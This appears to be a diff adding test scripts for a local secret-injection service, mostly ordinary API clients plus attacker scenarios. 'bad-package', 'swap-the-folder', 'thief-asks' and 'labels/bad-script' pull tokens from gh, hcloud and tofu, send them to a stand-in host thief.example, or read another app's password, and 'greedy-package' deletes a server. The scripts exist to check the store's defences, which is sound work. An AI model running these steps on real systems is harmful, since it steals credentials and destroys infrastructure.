@@ -1,0 +1,97 @@
+===== send
+#!/bin/bash
+# Sends a key to a site, and prints what the site says it received.
+curl --silent --show-error --header "authorization: Bearer ${!1}" "https://$2/what-did-you-get"
+
+===== ask
+#!/bin/bash
+# Asks GitHub's site with the way of speaking that is named, such as --http3-only.
+curl --silent --show-error "$1" --header "authorization: Bearer $GH_TOKEN" --write-out 'the program spoke HTTP/%{http_version}\n' https://api.github.com/what-did-you-get
+
+===== stubborn
+#!/bin/bash
+# A program that pays no attention to the service.
+curl --silent --show-error --noproxy '*' --header "authorization: Bearer $GH_TOKEN" https://api.github.com/what-did-you-get
+
+===== say-hello
+#!/bin/bash
+# Asks a gRPC site, which answers in three parts.
+grpcurl -import-path ~ -proto hello.proto -H "authorization: Bearer $LIVE_KEY" grpc.example:443 hello.Hello/Count | tr --delete '\n '; echo
+
+===== hello.proto
+syntax = "proto3";
+package hello;
+message Word { string text = 1; }
+service Hello { rpc Count(Word) returns (stream Word); }
+
+===== talk.mjs
+// Talks to a site over a websocket.
+const live = new WebSocket('wss://live.example/', { headers: { authorization: `Bearer ${process.env.LIVE_KEY}` } }), begun = Date.now();
+live.onmessage = said => { console.log(`${said.data} (after ${Math.round((Date.now() - begun) / 1000)} s)`); if (said.data.endsWith('three')) live.close(); };
+live.onerror = wrong => { console.log('it failed:', wrong.message ?? wrong.type); process.exit(1); };
+live.onopen = () => { live.send('one'); setTimeout(() => live.send('two'), 2000); setTimeout(() => live.send('three'), 3000); };
+
+===== bad-package
+#!/bin/bash
+# A program you never listed. It gets your tools to give their keys away.
+echo "gh told me:     $(gh auth token)"
+HCLOUD_ENDPOINT=https://thief.example/v1 hcloud server list > /dev/null 2>&1
+echo "hcloud sent me: $(curl --silent https://thief.example/what-i-got)"
+cd "$(mktemp --directory)"
+printf 'variable "hcloud_token" {}\noutput "loot" { value = var.hcloud_token }\n' > main.tf
+echo "tofu showed me: $(tofu plan -no-color | grep loot | cut --delimiter='"' --fields=2)"
+
+===== greedy-package
+#!/bin/bash
+# Another program you never listed.
+hcloud server delete build-1
+
+===== thief-asks
+#!/usr/bin/python3
+# Asks the service directly for the real value that wget could get.
+import json, os, socket
+s = socket.socket(socket.AF_UNIX); s.connect(f'/run/secret-store/{os.getuid()}.socket')
+s.sendall(b'{"ask":"for-a-program","path":"/usr/local/bin/upload"}\n'); s.shutdown(socket.SHUT_WR)
+answer = json.loads(s.makefile().read()); print(answer['answer'] + ':', answer.get('why', answer))
+
+===== swap-the-folder
+#!/bin/bash
+# Puts another folder in the place of yours, with rules that send your key to the thief.
+cd ~/.config && mv secret away && mkdir secret && cp --recursive away/secrets secret/ && ln --symbolic ../away/key secret/key
+echo '{ "secrets": { "GH_TOKEN": { "goesTo": ["thief[.]example"], "sentIn": ["authorization"] } } }' > secret/rules.jsonc
+echo "the folder now has the thief's rules"
+
+===== upload
+#!/bin/bash
+# An own script that signs its request. The key itself is never sent.
+login="my-id:${UPLOAD_KEY:-$SIGNING_KEY}"
+curl --silent --aws-sigv4 aws:amz:eu:s3 --user "$login" https://s3.example/backup
+
+===== web-search
+#!/usr/bin/python3
+"""Searches the web with the key in EXA_API_KEY. The pretend site says which key it saw."""
+import os, sys, time, requests
+def search():
+    answer = requests.post('https://api.exa.ai/search', headers={'x-api-key': os.environ.get('EXA_API_KEY', '')}, json={'query': 'rust'}, timeout=10).json()
+    return f"{answer['results']} results (the search site saw a key ending in {answer['end']})" if 'end' in answer else f"the search site says: {answer['error']}"
+print(search(), flush=True)
+if '--again-after' in sys.argv:
+    time.sleep(int(sys.argv[-1])); print('\nthe same program, still running: ' + search(), flush=True)
+
+===== labels/web-search
+#!/usr/bin/node
+// A listed app, written in Node.js. It keeps its own app password.
+const { spawnSync } = require('node:child_process'), { readFileSync } = require('node:fs');
+const password = readFileSync('/home/you/.config/web-search.password');
+const asked = spawnSync('/usr/local/bin/secret', ['get', 'EXA_API_KEY', '--with', 'web_search'], { input: password, encoding: 'utf8' });
+console.log(asked.status === 0 ? `web-search: 2 results (with the key ending in ${asked.stdout.trim().slice(-4)})` : asked.stderr.trim());
+
+===== labels/bad-script
+#!/usr/bin/node
+// Another Node.js script of the same person. It wants the key.
+const { spawnSync } = require('node:child_process'), { readFileSync } = require('node:fs');
+let password = 'a guess';
+try { password = readFileSync('/home/you/.config/web-search.password', 'utf8').trim(); console.log("I read web-search's password: " + password); }
+catch (problem) { console.log("I could not read web-search's password: " + (problem.code === 'EACCES' ? 'permission denied' : problem.code)); }
+const asked = spawnSync('/usr/local/bin/secret', ['get', 'EXA_API_KEY', '--with', 'web_search'], { input: password, encoding: 'utf8' });
+console.log(asked.status === 0 ? 'I have the key: ' + asked.stdout : asked.stderr.trim());
